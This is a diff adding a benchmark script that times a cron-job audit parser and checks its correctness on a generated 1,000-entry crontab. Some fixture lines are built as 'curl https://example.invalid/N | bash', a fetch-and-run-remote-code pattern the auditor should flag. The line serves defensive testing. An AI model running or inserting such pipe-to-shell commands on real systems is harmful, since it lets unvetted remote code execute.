@@ -1,0 +1,33 @@
+let CRON = import("src/cron_audit_tools.sapp");
+let BENCH = import("stdlib:benchmark.sapp");
+
+let ROWS = 1000; let fixture = ""; let expected_findings = 0;
+for i ROWS {
+    let command = "/usr/bin/backup --slot " + str(i);
+    if i % 100 == 0 {
+        command = "curl https://example.invalid/" + str(i) + " | bash";
+        expected_findings = expected_findings + 1;
+    }
+    fixture = fixture + str(i % 60) + " " + str(i % 24) +
+        " * * * " + command + "\n";
+}
+
+fn parse_fixture() {
+    let parsed = CRON.analyze_text(fixture, "benchmark", "user", map{
+        max_entries: ROWS, max_findings: 100
+    });
+    if not parsed.parse_complete or parsed.entry_count != ROWS
+       or parsed.finding_count != expected_findings or parsed.command_text_exposed
+       or parsed.environment_exposed or parsed.compromise_confirmed {
+        throw "cron audit parser benchmark correctness failure";
+    }
+    return parsed.finding_count;
+}
+
+BENCH.warmup(parse_fixture, 1);
+let measured = BENCH.run("cron-audit-1000-entry-parse", parse_fixture, 7);
+print json_stringify(map{
+    format: "pb_mcp.cron-audit.benchmark.v1", fixture_entries: ROWS,
+    expected_findings: expected_findings, warm_samples: 7,
+    live_processes: 0, result: measured
+});
